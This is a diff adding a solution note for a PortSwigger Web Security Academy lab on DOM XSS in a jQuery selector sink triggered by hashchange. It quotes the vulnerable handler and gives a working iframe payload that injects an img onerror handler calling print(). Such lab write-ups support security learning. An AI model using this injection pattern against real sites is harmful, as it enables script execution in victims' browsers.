@@ -207,6 +207,32 @@ viewed.***
 
 </details>
 
+<details>
+<summary>
+
+### Apprentice lab:<br> [DOM XSS in jQuery selector sink using a hashchange event](https://portswigger.net/web-security/cross-site-scripting/dom-based/lab-jquery-selector-hash-change-event)
+
+</summary>
+
+***This lab contains a [DOM-based cross-site scripting](https://portswigger.net/web-security/cross-site-scripting/dom-based) vulnerability on the home page. It uses jQuery's `$()` selector function to auto-scroll to a given post, whose title is passed via the `location.hash` property.<br>To solve the lab, deliver an exploit to the victim that calls the `print()` function in their browser.***
+
+- Solution
+
+    1. Run script and identify vulnerable code.
+        ```js
+        $(window).on('hashchange', function(){
+            var post = $('section.blog-list h2:contains(' + decodeURIComponent(window.location.hash.slice(1)) + ')');
+            if (post) post.get(0).scrollIntoView();
+        });
+        ```
+    2. *Go to exploit server and in the body write the exploit.
+        ```html
+        <iframe src="https://uuid.web-security-academy.net/#" onload="this.src+='<img src=1 onerror=print(1)>'">
+        ```
+    3. Click *Store* and *Delivere exploit to victim*.
+    
+</details>
+
 ## Scripts
 
 - Fetch vulnerable code found inbetween *script* tags.
